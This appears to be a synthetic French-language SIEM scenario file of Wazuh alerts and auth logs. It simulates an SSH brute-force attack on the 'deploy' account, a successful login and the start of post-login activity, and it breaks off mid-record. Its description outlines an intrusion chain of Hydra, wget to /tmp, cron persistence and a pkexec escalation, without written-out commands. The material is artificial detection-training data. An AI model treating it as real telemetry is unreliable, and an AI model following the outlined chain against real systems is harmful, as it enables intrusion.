@@ -1,0 +1,2193 @@
+{
+  "id": "S6",
+  "name": "Force brute SSH, connexion réussie et exécution post-authentification (Linux)",
+  "description": "Un serveur Ubuntu exposé subit une attaque par force brute SSH ; un mot de passe faible du compte deploy est trouvé ; l'attaquant se connecte depuis la même IP, télécharge et exécute un script, installe une tâche cron et tente une élévation de privilèges avec pkexec (CVE-2021-4034).",
+  "atomic_tests": [
+    "T1110.001 (Hydra contre sshd)",
+    "T1078.003",
+    "T1105 (wget vers /tmp)",
+    "T1053.003 (crontab)",
+    "T1068 (pkexec)"
+  ],
+  "alert": {
+    "_id": "S6-alert-027",
+    "timestamp": "2026-10-17T14:06:07.500+0000",
+    "agent": {
+      "id": "003",
+      "name": "UBU-SRV01",
+      "ip": "192.168.56.31"
+    },
+    "manager": {
+      "name": "wazuh-siem"
+    },
+    "decoder": {
+      "name": "sshd",
+      "parent": "sshd"
+    },
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "Oct 17 14:06:07",
+      "hostname": "ubu-srv01"
+    },
+    "location": "/var/log/auth.log",
+    "full_log": "Oct 17 14:06:07 ubu-srv01 sshd[2209]: Failed password for deploy from 192.0.2.77 port 51209 ssh2",
+    "data": {
+      "srcip": "192.0.2.77",
+      "srcport": "51209",
+      "dstuser": "deploy"
+    },
+    "rule": {
+      "id": "5763",
+      "level": 10,
+      "description": "sshd: brute force trying to get access to the system. Authentication failed.",
+      "mitre": {
+        "id": [
+          "T1110"
+        ]
+      },
+      "groups": [
+        "syslog",
+        "sshd",
+        "authentication_failures"
+      ],
+      "firedtimes": 1
+    }
+  },
+  "logs": [
+    {
+      "_id": "S6-evt-001",
+      "timestamp": "2026-10-17T14:00:30.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:00:30",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:00:30 ubu-srv01 sshd[1803]: Accepted publickey for admin from 192.168.56.10 port 50122 ssh2: ED25519 SHA256:q2Jf",
+      "data": {
+        "srcip": "192.168.56.10",
+        "srcport": "50122",
+        "dstuser": "admin"
+      }
+    },
+    {
+      "_id": "S6-evt-002",
+      "timestamp": "2026-10-17T14:00:31.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "pam",
+        "parent": "pam"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:00:31",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:00:31 ubu-srv01 sshd[1803]: pam_unix(sshd:session): session opened for user admin(uid=1000) by (uid=0)",
+      "data": {
+        "dstuser": "admin",
+        "uid": "1000"
+      }
+    },
+    {
+      "_id": "S6-evt-003",
+      "timestamp": "2026-10-17T14:01:35.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sudo"
+      },
+      "predecoder": {
+        "program_name": "sudo",
+        "timestamp": "Oct 17 14:01:35",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:01:35 ubu-srv01 sudo:    admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/apt-get update",
+      "data": {
+        "srcuser": "admin",
+        "dstuser": "root",
+        "tty": "pts/1",
+        "pwd": "/home/admin",
+        "command": "/usr/bin/apt-get update"
+      }
+    },
+    {
+      "_id": "S6-evt-004",
+      "timestamp": "2026-10-17T14:04:00.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "cron"
+      },
+      "predecoder": {
+        "program_name": "CRON",
+        "timestamp": "Oct 17 14:04:00",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/syslog",
+      "full_log": "Oct 17 14:04:00 ubu-srv01 CRON[1902]: (root) CMD (/usr/local/bin/backup.sh)",
+      "data": {
+        "srcuser": "root"
+      }
+    },
+    {
+      "_id": "S6-evt-005",
+      "timestamp": "2026-10-17T14:05:00.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:00",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:00 ubu-srv01 sshd[2200]: Failed password for invalid user oracle from 192.0.2.77 port 51200 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51200",
+        "srcuser": "oracle"
+      }
+    },
+    {
+      "_id": "S6-alert-006",
+      "timestamp": "2026-10-17T14:05:00.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:00",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:00 ubu-srv01 sshd[2200]: Failed password for invalid user oracle from 192.0.2.77 port 51200 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51200",
+        "srcuser": "oracle"
+      },
+      "rule": {
+        "id": "5710",
+        "level": 5,
+        "description": "sshd: Attempt to login using a non-existent user",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed",
+          "invalid_login"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-007",
+      "timestamp": "2026-10-17T14:05:07.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:07",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:07 ubu-srv01 sshd[2201]: Failed password for admin from 192.0.2.77 port 51201 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51201",
+        "dstuser": "admin"
+      }
+    },
+    {
+      "_id": "S6-alert-008",
+      "timestamp": "2026-10-17T14:05:07.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:07",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:07 ubu-srv01 sshd[2201]: Failed password for admin from 192.0.2.77 port 51201 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51201",
+        "dstuser": "admin"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-009",
+      "timestamp": "2026-10-17T14:05:15.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:15",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:15 ubu-srv01 sshd[2202]: Failed password for invalid user test from 192.0.2.77 port 51202 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51202",
+        "srcuser": "test"
+      }
+    },
+    {
+      "_id": "S6-alert-010",
+      "timestamp": "2026-10-17T14:05:15.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:15",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:15 ubu-srv01 sshd[2202]: Failed password for invalid user test from 192.0.2.77 port 51202 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51202",
+        "srcuser": "test"
+      },
+      "rule": {
+        "id": "5710",
+        "level": 5,
+        "description": "sshd: Attempt to login using a non-existent user",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed",
+          "invalid_login"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-011",
+      "timestamp": "2026-10-17T14:05:22.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:22",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:22 ubu-srv01 sshd[2203]: Failed password for ubuntu from 192.0.2.77 port 51203 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51203",
+        "dstuser": "ubuntu"
+      }
+    },
+    {
+      "_id": "S6-alert-012",
+      "timestamp": "2026-10-17T14:05:22.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:22",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:22 ubu-srv01 sshd[2203]: Failed password for ubuntu from 192.0.2.77 port 51203 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51203",
+        "dstuser": "ubuntu"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-013",
+      "timestamp": "2026-10-17T14:05:30.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:30",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:30 ubu-srv01 sshd[2204]: Failed password for invalid user postgres from 192.0.2.77 port 51204 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51204",
+        "srcuser": "postgres"
+      }
+    },
+    {
+      "_id": "S6-alert-014",
+      "timestamp": "2026-10-17T14:05:30.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:30",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:30 ubu-srv01 sshd[2204]: Failed password for invalid user postgres from 192.0.2.77 port 51204 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51204",
+        "srcuser": "postgres"
+      },
+      "rule": {
+        "id": "5710",
+        "level": 5,
+        "description": "sshd: Attempt to login using a non-existent user",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed",
+          "invalid_login"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-015",
+      "timestamp": "2026-10-17T14:05:37.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:37",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:37 ubu-srv01 sshd[2205]: Failed password for invalid user git from 192.0.2.77 port 51205 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51205",
+        "srcuser": "git"
+      }
+    },
+    {
+      "_id": "S6-alert-016",
+      "timestamp": "2026-10-17T14:05:37.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:37",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:37 ubu-srv01 sshd[2205]: Failed password for invalid user git from 192.0.2.77 port 51205 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51205",
+        "srcuser": "git"
+      },
+      "rule": {
+        "id": "5710",
+        "level": 5,
+        "description": "sshd: Attempt to login using a non-existent user",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed",
+          "invalid_login"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-017",
+      "timestamp": "2026-10-17T14:05:45.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:45",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:45 ubu-srv01 sshd[2206]: Failed password for deploy from 192.0.2.77 port 51206 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51206",
+        "dstuser": "deploy"
+      }
+    },
+    {
+      "_id": "S6-alert-018",
+      "timestamp": "2026-10-17T14:05:45.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:45",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:45 ubu-srv01 sshd[2206]: Failed password for deploy from 192.0.2.77 port 51206 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51206",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-019",
+      "timestamp": "2026-10-17T14:05:52.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:52",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:52 ubu-srv01 sshd[2207]: Failed password for deploy from 192.0.2.77 port 51207 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51207",
+        "dstuser": "deploy"
+      }
+    },
+    {
+      "_id": "S6-alert-020",
+      "timestamp": "2026-10-17T14:05:52.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:05:52",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:05:52 ubu-srv01 sshd[2207]: Failed password for deploy from 192.0.2.77 port 51207 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51207",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-021",
+      "timestamp": "2026-10-17T14:06:00.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:00",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:00 ubu-srv01 sshd[2208]: Failed password for deploy from 192.0.2.77 port 51208 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51208",
+        "dstuser": "deploy"
+      }
+    },
+    {
+      "_id": "S6-alert-022",
+      "timestamp": "2026-10-17T14:06:00.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:00",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:00 ubu-srv01 sshd[2208]: Failed password for deploy from 192.0.2.77 port 51208 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51208",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-023",
+      "timestamp": "2026-10-17T14:06:07.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:07",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:07 ubu-srv01 sshd[2209]: Failed password for deploy from 192.0.2.77 port 51209 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51209",
+        "dstuser": "deploy"
+      }
+    },
+    {
+      "_id": "S6-alert-024",
+      "timestamp": "2026-10-17T14:06:07.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:07",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:07 ubu-srv01 sshd[2209]: Failed password for deploy from 192.0.2.77 port 51209 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51209",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-025",
+      "timestamp": "2026-10-17T14:06:15.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:15",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:15 ubu-srv01 sshd[2210]: Failed password for deploy from 192.0.2.77 port 51210 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51210",
+        "dstuser": "deploy"
+      }
+    },
+    {
+      "_id": "S6-alert-026",
+      "timestamp": "2026-10-17T14:06:15.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:15",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:15 ubu-srv01 sshd[2210]: Failed password for deploy from 192.0.2.77 port 51210 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51210",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5760",
+        "level": 5,
+        "description": "sshd: authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110.001",
+            "T1021.004"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failed"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-alert-027",
+      "timestamp": "2026-10-17T14:06:07.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:07",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:07 ubu-srv01 sshd[2209]: Failed password for deploy from 192.0.2.77 port 51209 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51209",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5763",
+        "level": 10,
+        "description": "sshd: brute force trying to get access to the system. Authentication failed.",
+        "mitre": {
+          "id": [
+            "T1110"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failures"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-028",
+      "timestamp": "2026-10-17T14:06:32.400+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:32",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:32 ubu-srv01 sshd[2290]: Accepted password for deploy from 192.0.2.77 port 51311 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51311",
+        "dstuser": "deploy"
+      }
+    },
+    {
+      "_id": "S6-alert-029",
+      "timestamp": "2026-10-17T14:06:32.400+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:32",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:32 ubu-srv01 sshd[2290]: Accepted password for deploy from 192.0.2.77 port 51311 ssh2",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51311",
+        "dstuser": "deploy"
+      },
+      "rule": {
+        "id": "5715",
+        "level": 3,
+        "description": "sshd: authentication success.",
+        "mitre": {
+          "id": [
+            "T1078",
+            "T1021"
+          ]
+        },
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_success"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-030",
+      "timestamp": "2026-10-17T14:06:32.900+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "pam",
+        "parent": "pam"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:32",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:32 ubu-srv01 sshd[2290]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+      "data": {
+        "dstuser": "deploy",
+        "uid": "1001"
+      }
+    },
+    {
+      "_id": "S6-alert-031",
+      "timestamp": "2026-10-17T14:06:32.900+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "pam",
+        "parent": "pam"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:06:32",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:06:32 ubu-srv01 sshd[2290]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+      "data": {
+        "dstuser": "deploy",
+        "uid": "1001"
+      },
+      "rule": {
+        "id": "5501",
+        "level": 3,
+        "description": "PAM: Login session opened.",
+        "mitre": {
+          "id": [
+            "T1078"
+          ]
+        },
+        "groups": [
+          "pam",
+          "syslog",
+          "authentication_success"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-032",
+      "timestamp": "2026-10-17T14:07:11.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:11",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246031.000:831): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2301 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"id\" exe=\"/usr/bin/id\" key=\"audit-wazuh-c\" type=EXECVE argc=1 a0=\"id\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "831",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/id",
+          "command": "id",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2301",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "id"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-evt-033",
